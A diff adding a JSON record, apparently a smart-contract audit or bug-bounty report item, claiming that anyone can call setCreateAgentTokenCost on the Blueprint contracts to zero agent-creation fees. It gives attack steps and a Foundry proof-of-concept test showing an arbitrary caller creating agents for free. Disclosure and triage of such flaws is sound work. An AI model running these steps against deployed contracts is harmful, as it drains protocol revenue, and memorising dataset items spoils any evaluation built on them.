@@ -1,0 +1,47 @@
+{
+ "report_id": "9002",
+ "claimed_severity": "High",
+ "title": "Unrestricted `setCreateAgentTokenCost()` allows anyone to zero out agent creation fees and drain protocol revenue",
+ "target_contracts": [
+  "Blueprint",
+  "BlueprintCore",
+  "BlueprintV5"
+ ],
+ "target_functions": [
+  "setCreateAgentTokenCost",
+  "createAgentWithToken",
+  "createAgent",
+  "addPaymentAddress",
+  "setUpdateCreateAgentTokenCost",
+  "payWithERC20"
+ ],
+ "preconditions": [
+  "Owner has registered at least one payment token via addPaymentAddress()",
+  "Owner has set a non-zero CREATE_AGENT_OP cost via setCreateAgentTokenCost()",
+  "Attacker needs no whitelist status, NFT, or token balance",
+  "BlueprintV5 proxy is deployed on the chain"
+ ],
+ "attacker_capabilities": [
+  "any arbitrary caller / any EOA",
+  "no special privileges or token balance required",
+  "can send transactions directly to the contract"
+ ],
+ "attack_steps": [
+  "Observe on-chain that paymentOpCostMp[USDC][CREATE_AGENT_OP] is non-zero (e.g. 100e6)",
+  "Call setCreateAgentTokenCost(USDC, 0) directly; report claims no owner check on caller so the tx succeeds and emits CreateAgentTokenCost(USDC, 0)",
+  "Call createAgentWithToken(projectId, base64Proposal, workerAddress, serverURL, USDC) repeatedly; each call takes the cost == 0 branch in createAgent() so payWithERC20 is skipped and no tokens reach feeCollectionWalletAddress",
+  "Mint unlimited free agents; optionally grief by setting absurd costs for other tokens or repeatedly toggling costs to disrupt accounting"
+ ],
+ "claimed_impact": "Anyone can zero out the agent creation cost, so all subsequent createAgentWithToken calls bypass payment and the protocol's fee-collection wallet receives zero revenue, permanently breaking the business model until the owner resets the cost (which the attacker can zero again).",
+ "impact_type": "fund_loss",
+ "has_coded_poc": true,
+ "coded_poc": "function test_AnyoneCanZeroCreationCost() public {\n    address attacker = makeAddr(\"attacker\");\n\n    // owner registers token and sets a 100e18 creation cost\n    blueprint.addPaymentAddress(address(mockToken));\n    blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);\n\n    // attacker zeroes the cost — no owner check stops this\n    vm.prank(attacker);\n    blueprint.setCreateAgentTokenCost(address(mockToken), 0);\n\n    // attacker creates an agent with zero balance and zero allowance\n    vm.prank(attacker);\n    bytes32 reqId = blueprint.createAgentWithToken(\n        projectId, \"proposal\", workerAddress, \"https://server\", address(mockToken)\n    );\n\n    // agent created, fee wallet got nothing\n    assertEq(mockToken.balanceOf(address(0x7D8be0Dd8915E3511fFDDABDD631812be824f578)), 0);\n    assertTrue(reqId != 0);\n}",
+ "report_functions": [
+  "addPaymentAddress",
+  "createAgent",
+  "createAgentWithToken",
+  "payWithERC20",
+  "setCreateAgentTokenCost",
+  "setUpdateCreateAgentTokenCost"
+ ]
+}
